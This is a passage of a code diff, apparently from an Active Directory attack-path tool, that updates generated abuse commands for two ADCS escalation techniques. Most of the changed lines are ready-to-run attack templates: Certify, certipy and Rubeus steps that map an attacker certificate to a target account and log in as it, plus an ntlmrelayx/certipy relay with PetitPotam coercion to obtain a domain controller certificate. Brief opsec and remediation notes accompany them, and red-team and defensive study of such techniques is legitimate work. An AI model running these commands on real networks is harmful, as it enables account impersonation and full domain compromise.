+        `${me} set object '${tgt}' altSecurityIdentities -v 'X509:<SHA1-PUKEY><thumbprint>'\n` +
+        `# Step 5: Log in as the target with it\n` +
+        `certipy auth -pfx attacker.pfx -username '${tgt}' -domain ${dom} -dc-ip <dc_ip>\n` +
+        `# Cleanup: remove the mapping (add -v with each old value if there were any)\n` +
+        `${me} set object '${tgt}' altSecurityIdentities`;
+    },
+    windowsAbuse: ({ tgtName, tgtKind, dom }) => {
+      const tgt = tgtKind === "Computer" ? computerSam(tgtName) : stripDomain(tgtName);
+      const obj = `Get-ADObject -LDAPFilter '(sAMAccountName=${tgt})'`;
+      return `# Step 1: As SYSTEM on a domain computer, get a computer certificate (Certify 2.0); it holds no UPN\n` +
+        `Certify.exe request --ca '<ca_fqdn>\\<ca>' --template Machine --machine\n` +
+        `# Step 2: Save the PFX it printed and read its SHA-1 thumbprint\n` +
+        `[IO.File]::WriteAllBytes("$pwd\\attacker.pfx", [Convert]::FromBase64String('<pfx_base64>'))\n` +
+        `(Get-PfxCertificate .\\attacker.pfx).Thumbprint.ToLower()\n` +
+        `# Step 3: Map the certificate to the target\n` +
+        `${obj} | Set-ADObject -Add @{altSecurityIdentities='X509:<SHA1-PUKEY><thumbprint>'}\n` +
+        `# Step 4: Log in as the target with it\n` +
+        `Rubeus.exe asktgt /user:${tgt} /domain:${dom} /certificate:attacker.pfx /getcredentials /show /ptt\n` +
+        `# Cleanup: remove the mapping\n` +
+        `${obj} | Set-ADObject -Remove @{altSecurityIdentities='X509:<SHA1-PUKEY><thumbprint>'}`;
+    },
     opsec: "Logs Directory Service Changes Event ID 5136 modifying altSecurityIdentities plus Kerberos PKINIT Event ID 4768.",
     remediation: "Restrict WriteProperty(altSecurityIdentities) on user and computer objects and enforce StrongCertificateBindingEnforcement=2.",
     references: ["SpecterOps ADCS ESC14", "MITRE ATT&CK T1649"]
@@ -1377,13 +1485,19 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     category: "ADCS Escalation",
     mitre: "T1649 (ADCS ICPR RPC Relay)",
     summary: "Enterprise CA ICPR RPC interface does not enforce IF_ENFORCEENCRYPTICERTREQUEST, enabling NTLM relay over MS-ICPR to enroll certificates on behalf of coerced hosts.",
-    linuxAbuse: ({ tgtName }) =>
-      `# Start an RPC relay targeting CA '${stripDomain(tgtName)}'\n` +
-      `certipy relay -target 'rpc://<ca_host>' -ca '${stripDomain(tgtName)}' -template DomainController\n` +
-      `# Coerce a Domain Controller toward the relay\n` +
-      `petitpotam.py -u '<user>' -p '<pass>' <attacker_ip> <target_dc>`,
+    linuxAbuse: ({ tgtName }) => {
+      const ca = stripDomain(tgtName);
+      return `# Terminal 1: Start an RPC relay targeting CA '${ca}'\n` +
+        `certipy relay -target 'rpc://<ca_host>' -ca '${ca}' -template DomainController\n` +
+        `# Or with Impacket:\n` +
+        `impacket-ntlmrelayx -t 'rpc://<ca_host>' -rpc-mode ICPR -icpr-ca-name '${ca}' -smb2support --template DomainController\n` +
+        `# Terminal 2: Coerce a Domain Controller toward the relay\n` +
+        `PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> <target_dc>\n` +
+        `# Step 3: Log in as the DC with the certificate the relay saved\n` +
+        `certipy auth -pfx '<dc_name>.pfx' -dc-ip <dc_ip>`;
+    },
     windowsAbuse: ({ tgtName }) =>
-      `# Audit InterfaceFlags on CA:\ncertutil -config "${stripDomain(tgtName)}" -getreg CA\\InterfaceFlags`,
+      `# Audit InterfaceFlags on CA:\ncertutil -config '<ca_fqdn>\\${stripDomain(tgtName)}' -getreg CA\\InterfaceFlags`,
     opsec: "Coerced RPC authentication leaves CA certificate issuance logs (Event ID 4886/4887) and SMB/RPC coercion traffic.",
     remediation: "Enable IF_ENFORCEENCRYPTICERTREQUEST (0x200) on CA Config\\InterfaceFlags and restart the CertSvc service.",
     references: ["SpecterOps / Certipy ESC11", "MITRE ATT&CK T1649"]
